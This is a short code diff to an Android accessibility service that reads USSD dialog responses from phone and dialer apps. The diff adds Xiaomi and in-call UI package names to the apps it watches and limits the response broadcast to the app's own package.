@@ -28,6 +28,7 @@ public class USSDAccessibilityService extends AccessibilityService {
         String pkg = packageName.toString();
         boolean ussdWindow = pkg.contains("phone") || pkg.contains("telecom")
             || pkg.contains("dialer") || pkg.contains("systemui")
+            || pkg.contains("incallui") || pkg.contains("miui") || pkg.contains("xiaomi")
             || (className != null && className.toString().contains("AlertDialog"));
 
         if (!ussdWindow) return;
@@ -41,6 +42,7 @@ public class USSDAccessibilityService extends AccessibilityService {
         String text = sb.toString().trim();
         if (text.length() > 0) {
             android.content.Intent intent = new android.content.Intent("com.mall.management.USSD_RESPONSE");
+            intent.setPackage(getPackageName());
             intent.putExtra("response", text);
             sendBroadcast(intent);
         }
@@ -91,11 +93,15 @@ public class USSDAccessibilityService extends AccessibilityService {
         info.packageNames = new String[] {
             "com.android.phone",
             "com.android.server.telecom",
+            "com.android.incallui",
             "com.google.android.dialer",
             "com.coloros.phone",
             "com.oplus.dialer",
             "com.realme.dialer",
-            "com.samsung.android.dialer"
+            "com.samsung.android.dialer",
+            "com.miui.phone",
+            "com.miui.dialer",
+            "com.xiaomi.phone"
         };
         setServiceInfo(info);
     }
